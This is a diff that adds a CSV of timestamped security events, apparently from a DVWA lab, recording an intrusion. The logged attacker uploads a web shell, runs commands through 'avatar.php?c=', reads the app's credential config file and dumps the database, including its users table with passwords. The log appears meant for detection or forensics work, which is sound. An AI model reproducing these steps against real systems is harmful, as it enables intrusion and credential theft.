@@ -1,0 +1,35 @@
+Time,Host,Event
+1794811087,WEB01 auditd,sh -c -- id
+1794811088,WEB01 apache,Upload /dvwa/vulnerabilities/upload/
+1794811088,WEB01 apache,WebShellCall /dvwa/hackable/uploads/avatar.php?c=id
+1794812735,DB01 mariadb,AuthFail 		    73 Connect	Access denied for user 'dvwa'@'10.10.30.10' (using password: YES)
+1794812867,DB01 mariadb,AuthFail 		    74 Connect	Access denied for user 'dvwa'@'10.10.30.10' (using password: YES)
+1794812870,DB01 mariadb,AuthFail 		    75 Connect	Access denied for user 'dvwa'@'10.10.30.10' (using password: YES)
+1794813047,DB01 mariadb,AuthFail 		    76 Connect	Access denied for user 'dvwa'@'10.10.30.10' (using password: YES)
+1794813299,DB01 mariadb,AuthFail 		    77 Connect	Access denied for user 'dvwa'@'10.10.30.10' (using password: YES)
+1794813365,WEB01 auditd,mariadb-dump -h 10.10.20.20 -u dvwa -p***REDACTED*** dvwa
+1794813365,WEB01 auditd,sh -c -- mariadb-dump -h 10.10.20.20 -u dvwa -p***REDACTED*** dvwa
+1794813365,WEB01 auditd,sh -c -- mariadb -h 10.10.20.20 -u dvwa -pwrong -e select 1
+1794813365,WEB01 auditd,sh -c -- cat /var/www/html/dvwa/config/config.inc.php
+1794813366,WEB01 apache,WebShellCall /dvwa/hackable/uploads/avatar.php?c=mariadb-dump+-h+10.10.20.20+-u+dvwa+-p***REDACTED***+dvwa
+1794813366,WEB01 apache,WebShellCall /dvwa/hackable/uploads/avatar.php?c=mariadb+-h+10.10.20.20+-u+dvwa+-pwrong+-e+select+1
+1794813366,WEB01 apache,WebShellCall /dvwa/hackable/uploads/avatar.php?c=cat+%2Fvar%2Fwww%2Fhtml%2Fdvwa%2Fconfig%2Fconfig.inc.php
+1794813368,DB01 mariadb,"SchemaEnum 		    79 Query	SELECT LOGFILE_GROUP_NAME, FILE_NAME, TOTAL_EXTENTS, INITIAL_SIZE, ENGINE, EXTRA FROM INFORMATION_SCHEMA.FILES WHERE FILE_TYPE = 'UNDO LOG' AND FILE_NAME IS NOT NULL AND LOGFILE_GROUP_NAME IS NOT NULL AND LOGFILE_GROUP_NAME IN (SELECT DISTINCT LOGFILE_GROUP_NAME FROM INFORMATION_SCHEMA.FILES WHERE FILE_TYPE = 'DATAFILE' AND TABLESPACE_NAME IN (SELECT DISTINCT TABLESPACE_NAME FROM INFORMATION_SCHEMA.PARTITIONS WHERE TABLE_SCHEMA IN ('dvwa'))) GROUP BY LOGFILE_GROUP_NAME, FILE_NAME, ENGINE, TOTAL_EXTENTS, INITIAL_SIZE ORDER BY LOGFILE_GROUP_NAME"
+1794813368,DB01 mariadb,"DumpTool 		    79 Query	SELECT /*!40001 SQL_NO_CACHE */ `comment_id`, `comment`, `name` FROM `guestbook`"
+1794813368,DB01 mariadb,"SchemaEnum 		    79 Query	SELECT DISTINCT TABLESPACE_NAME, FILE_NAME, LOGFILE_GROUP_NAME, EXTENT_SIZE, INITIAL_SIZE, ENGINE FROM INFORMATION_SCHEMA.FILES WHERE FILE_TYPE = 'DATAFILE' AND TABLESPACE_NAME IN (SELECT DISTINCT TABLESPACE_NAME FROM INFORMATION_SCHEMA.PARTITIONS WHERE TABLE_SCHEMA IN ('dvwa')) ORDER BY TABLESPACE_NAME, LOGFILE_GROUP_NAME"
+1794813368,DB01 mariadb,"SchemaEnum 		    79 Query	SELECT engine, table_type FROM INFORMATION_SCHEMA.TABLES WHERE table_schema = DATABASE() AND table_name = 'access_log'"
+1794813368,DB01 mariadb,"SchemaEnum 		    79 Query	select column_name, extra, generation_expression, data_type from information_schema.columns where table_schema=database() and table_name='access_log' order by ordinal_position"
+1794813368,DB01 mariadb,"DumpTool 		    79 Query	SELECT /*!40001 SQL_NO_CACHE */ `id`, `user_id`, `target_id`, `action`, `timestamp` FROM `access_log`"
+1794813368,DB01 mariadb,SchemaEnum 		    79 Query	SELECT TRIGGER_NAME FROM INFORMATION_SCHEMA.TRIGGERS WHERE EVENT_OBJECT_SCHEMA = DATABASE() AND EVENT_OBJECT_TABLE = 'access_log'
+1794813368,DB01 mariadb,"SchemaEnum 		    79 Query	SELECT engine, table_type FROM INFORMATION_SCHEMA.TABLES WHERE table_schema = DATABASE() AND table_name = 'guestbook'"
+1794813368,DB01 mariadb,"SchemaEnum 		    79 Query	select column_name, extra, generation_expression, data_type from information_schema.columns where table_schema=database() and table_name='guestbook' order by ordinal_position"
+1794813368,DB01 mariadb,AuthFail 		    78 Connect	Access denied for user 'dvwa'@'10.10.30.10' (using password: YES)
+1794813368,DB01 mariadb,SchemaEnum 		    79 Query	SELECT TRIGGER_NAME FROM INFORMATION_SCHEMA.TRIGGERS WHERE EVENT_OBJECT_SCHEMA = DATABASE() AND EVENT_OBJECT_TABLE = 'guestbook'
+1794813368,DB01 mariadb,"SchemaEnum 		    79 Query	SELECT engine, table_type FROM INFORMATION_SCHEMA.TABLES WHERE table_schema = DATABASE() AND table_name = 'security_log'"
+1794813368,DB01 mariadb,"SchemaEnum 		    79 Query	select column_name, extra, generation_expression, data_type from information_schema.columns where table_schema=database() and table_name='security_log' order by ordinal_position"
+1794813368,DB01 mariadb,"DumpTool 		    79 Query	SELECT /*!40001 SQL_NO_CACHE */ `id`, `user_id`, `target_id`, `action`, `timestamp`, `ip_address` FROM `security_log`"
+1794813368,DB01 mariadb,SchemaEnum 		    79 Query	SELECT TRIGGER_NAME FROM INFORMATION_SCHEMA.TRIGGERS WHERE EVENT_OBJECT_SCHEMA = DATABASE() AND EVENT_OBJECT_TABLE = 'security_log'
+1794813368,DB01 mariadb,"SchemaEnum 		    79 Query	SELECT engine, table_type FROM INFORMATION_SCHEMA.TABLES WHERE table_schema = DATABASE() AND table_name = 'users'"
+1794813368,DB01 mariadb,"SchemaEnum 		    79 Query	select column_name, extra, generation_expression, data_type from information_schema.columns where table_schema=database() and table_name='users' order by ordinal_position"
+1794813368,DB01 mariadb,"DumpTool 		    79 Query	SELECT /*!40001 SQL_NO_CACHE */ `user_id`, `first_name`, `last_name`, `user`, `password`, `avatar`, `last_login`, `failed_login`, `role`, `account_enabled` FROM `users`"
+1794813368,DB01 mariadb,SchemaEnum 		    79 Query	SELECT TRIGGER_NAME FROM INFORMATION_SCHEMA.TRIGGERS WHERE EVENT_OBJECT_SCHEMA = DATABASE() AND EVENT_OBJECT_TABLE = 'users'
